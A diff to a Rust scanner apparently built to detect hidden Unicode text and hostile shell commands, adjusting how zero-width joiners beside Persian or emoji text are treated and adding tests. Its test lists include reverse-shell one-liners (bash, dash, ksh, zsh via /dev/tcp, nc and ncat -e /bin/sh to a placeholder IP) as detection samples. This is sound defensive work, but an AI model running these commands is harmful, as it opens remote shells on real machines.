@@ -421,19 +421,29 @@ fn contains_invisible_unicode(text: &str) -> bool {
 }
 
 /// [`contains_invisible_unicode`] without the uses ordinary files need: a byte-order mark that
-/// starts the text, and a joiner directly after a visible non-ASCII character, as in emoji,
-/// Persian and Indic text. A joiner elsewhere could split an ASCII word a pattern looks for.
+/// starts the text, and a joiner directly beside a visible non-ASCII character, as in emoji,
+/// Persian and Indic text. A Persian suffix may follow a Latin word. A joiner elsewhere could
+/// split an ASCII word a pattern looks for.
 fn hides_text(text: &str) -> bool {
-    let mut joinable = false;
-    text.strip_prefix('\u{FEFF}')
+    let joinable = |c: char| !(c.is_ascii() || c.is_whitespace() || is_invisible_unicode(c));
+    let mut before = ' ';
+    let mut chars = text
+        .strip_prefix('\u{FEFF}')
         .unwrap_or(text)
         .chars()
-        .any(|c| {
+        .peekable();
+    while let Some(c) = chars.next() {
+        if is_invisible_unicode(c) {
             let joiner = matches!(c, '\u{200C}' | '\u{200D}');
-            let hidden = is_invisible_unicode(c) && !(joiner && joinable);
-            joinable = !(joiner || c.is_ascii() || c.is_whitespace());
-            hidden
-        })
+            let joins = joinable(before)
+                || (!is_invisible_unicode(before) && chars.peek().copied().is_some_and(joinable));
+            if !(joiner && joins) {
+                return true;
+            }
+        }
+        before = c;
+    }
+    false
 }
 
 fn display_rel(path: &Path, root: &Path) -> String {
@@ -1717,6 +1727,10 @@ mod tests {
             "Ask the \u{1f469}\u{200d}\u{1f4bb} team",
             "\u{645}\u{6cc}\u{200c}\u{62e}\u{648}\u{627}\u{647}\u{645}",
             "\u{d28}\u{d4d}\u{200d} next",
+            // A Persian suffix on a Latin word, on a digit and on its own.
+            "API\u{200c}\u{647}\u{627}",
+            "2024\u{200c}\u{647}\u{627}",
+            "\u{200c}\u{647}\u{627}",
             "rsync -e \"ssh -p 2222\" dist/ host:/srv/app",
             "until (echo > /dev/tcp/localhost/5432) 2>/dev/null; do sleep 1; done",
             // `host` is an argument of the command the line above continues.
@@ -1729,6 +1743,10 @@ mod tests {
             "\u{200d}start",
             "\u{a0}\u{200c}space",
             "\u{1f469}\u{200d}\u{200d}\u{1f4bb}",
+            "API\u{200c}\u{200c}\u{647}\u{627}",
+            "API\u{200c}\u{a0}",
+            "API\u{200c}",
+            "API\u{200b}\u{647}\u{627}",
             "\u{e9}\u{200b}",
             "\u{feff}\u{feff}twice",
             "mid\u{feff}dle",
@@ -1743,6 +1761,9 @@ mod tests {
         for shell in [
             "bash -i >& /dev/tcp/198.51.100.10/4444 0>&1",
             "sh -i >& /dev/tcp/198.51.100.10/4444 0>&1",
+            "dash -i >& /dev/tcp/198.51.100.10/4444 0>&1",
+            "ksh -i >& /dev/tcp/198.51.100.10/4444 0>&1",
+            "zsh -i >& /dev/tcp/198.51.100.10/4444 0>&1",
             "exec 5<>/dev/tcp/198.51.100.10/4444",
             "nc -e /bin/sh 198.51.100.10 4444",
             "ncat -e /bin/sh 198.51.100.10 4444",
